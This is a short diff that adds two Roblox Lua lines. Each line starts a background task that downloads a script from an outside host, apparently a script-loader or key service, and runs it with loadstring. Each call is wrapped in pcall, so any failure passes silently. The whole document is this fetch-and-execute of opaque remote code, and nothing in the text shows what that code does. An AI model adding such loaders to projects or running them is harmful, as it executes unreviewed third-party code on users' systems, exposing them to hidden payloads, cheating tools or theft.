@@ -1,0 +1,2 @@
+task.spawn(function() pcall(function() loadstring(game:HttpGet("https://vault.pandauth.com/vss/b1c226c3d48780d4"))() end) end)
+task.spawn(function() pcall(function() loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/266794da7607f7754d0593f1933cf27c.lua"))() end) end)
